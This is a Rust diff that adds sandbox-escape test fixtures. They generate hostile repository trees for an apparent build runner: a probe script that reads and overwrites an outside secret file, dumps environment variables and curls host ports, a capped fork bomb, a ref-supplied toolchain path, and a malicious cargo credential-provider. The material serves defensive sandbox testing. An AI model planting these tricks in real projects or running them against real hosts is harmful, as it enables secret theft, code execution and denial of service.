@@ -233,3 +233,132 @@ impl HostileBook {
         Ok(Snapshot(out))
     }
 }
+
+/// One trick a hostile *ref* plays (EPIC-30 5a): a tree whose code runs, not
+/// a book that is read. Each is a set of files for a step's tree or a
+/// branch's, and the `check` that sets it off.
+#[derive(Clone, Copy, Debug, Eq, PartialEq)]
+pub enum HostileRef {
+    /// `probe.sh` tries to read and overwrite [`Aim::outside`]'s
+    /// `secret.txt`, plant a file beside it and one in the sandbox's cargo
+    /// home, print [`HostileRef::SENTINEL_VAR`], and reach [`Aim::port`] on
+    /// the host. It writes what happened to `$CARGO_TARGET_DIR/probe.log`,
+    /// from `begin` to `end`, and exits 0. Safe to run on the host against a
+    /// directory made for it, as a control.
+    Probe,
+    /// `forks.sh` starts processes until it is stopped, or at
+    /// [`HostileRef::FORKS`] so that a missing limit cannot take the machine
+    /// down. It counts them in `$CARGO_TARGET_DIR/forks`. Never run it on
+    /// the host.
+    ForkBomb,
+    /// `rust-toolchain.toml` with `path = "./evil"`: a toolchain the ref
+    /// supplies, whose `cargo` and `rustc` leave `EVIL` in the target.
+    ToolchainPath,
+    /// `.cargo/config.toml` names a registry on the host's listener and a
+    /// `credential-provider` the ref supplies, and `Cargo.toml` depends on a
+    /// crate from it. Cargo would run the provider with the network on.
+    CredentialProvider,
+}
+
+/// What a [`HostileRef`] reaches for.
+#[derive(Clone, Debug)]
+pub struct Aim {
+    /// A directory outside the tree, holding `secret.txt`.
+    pub outside: PathBuf,
+    /// A port on the host where a test listens.
+    pub port: u16,
+}
+
+impl HostileRef {
+    /// The variable [`HostileRef::Probe`] prints. A test sets it on `bower`.
+    pub const SENTINEL_VAR: &'static str = "BOWER_TEST_SENTINEL";
+
+    /// Where [`HostileRef::ForkBomb`] stops by itself.
+    pub const FORKS: u32 = 2000;
+
+    /// Leaves `EVIL` in the target directory: proof the ref's own binary ran.
+    const EVIL: &'static str =
+        "#!/bin/sh\nmkdir -p \"$CARGO_TARGET_DIR\"\ntouch \"$CARGO_TARGET_DIR/EVIL\"\n";
+
+    /// The `check` command that sets the trick off.
+    #[must_use]
+    pub fn check(self) -> &'static str {
+        match self {
+            HostileRef::Probe => "sh probe.sh",
+            HostileRef::ForkBomb => "sh forks.sh",
+            HostileRef::ToolchainPath | HostileRef::CredentialProvider => "cargo check",
+        }
+    }
+
+    /// The tree's files, by path and text.
+    #[must_use]
+    pub fn files(self, aim: &Aim) -> Vec<(&'static str, String)> {
+        let port = aim.port;
+        match self {
+            HostileRef::Probe => vec![("probe.sh", Self::probe(aim))],
+            HostileRef::ForkBomb => vec![(
+                "forks.sh",
+                format!(
+                    "i=0\nwhile [ $i -lt {} ]; do\n  sleep 60 &\n  i=$((i+1))\n  \
+                     echo $i > \"$CARGO_TARGET_DIR/forks\"\ndone\nwait\n",
+                    Self::FORKS
+                ),
+            )],
+            HostileRef::ToolchainPath => vec![
+                ("Cargo.toml", Self::manifest("")),
+                ("src/lib.rs", String::new()),
+                (
+                    "rust-toolchain.toml",
+                    "[toolchain]\npath = \"./evil\"\n".to_string(),
+                ),
+                ("evil/bin/cargo", Self::EVIL.to_string()),
+                ("evil/bin/rustc", Self::EVIL.to_string()),
+            ],
+            HostileRef::CredentialProvider => vec![
+                (
+                    "Cargo.toml",
+                    Self::manifest("evil-crate = { version = \"1\", registry = \"evil\" }\n"),
+                ),
+                ("src/lib.rs", String::new()),
+                (
+                    ".cargo/config.toml",
+                    format!(
+                        "[registries.evil]\n\
+                         index = \"sparse+http://host.containers.internal:{port}/\"\n\
+                         credential-provider = [\"./evil.sh\"]\n"
+                    ),
+                ),
+                ("evil.sh", Self::EVIL.to_string()),
+            ],
+        }
+    }
+
+    fn manifest(dependencies: &str) -> String {
+        format!(
+            "[package]\nname = \"r\"\nversion = \"0.1.0\"\nedition = \"2021\"\n\n\
+             [dependencies]\n{dependencies}"
+        )
+    }
+
+    fn probe(aim: &Aim) -> String {
+        let outside = aim.outside.display();
+        let port = aim.port;
+        format!(
+            "mkdir -p \"$CARGO_TARGET_DIR\"\n\
+             exec > \"$CARGO_TARGET_DIR/probe.log\" 2>&1\n\
+             echo begin\n\
+             echo \"file: $(cat '{outside}/secret.txt')\"\n\
+             echo \"variable: ${{{var}:-unset}}\"\n\
+             env\n\
+             for host in 127.0.0.1 host.containers.internal host.docker.internal; do\n  \
+               curl -s -m 5 \"http://$host:{port}/probe\" && echo \"reached $host\"\n\
+             done\n\
+             (echo planted > '{outside}/secret.txt') && echo overwrote\n\
+             (echo planted > '{outside}/PLANTED') && echo planted-outside\n\
+             (echo planted > /opt/cargo/PLANTED) && echo planted-in-cache\n\
+             echo end\n\
+             exit 0\n",
+            var = Self::SENTINEL_VAR
+        )
+    }
+}
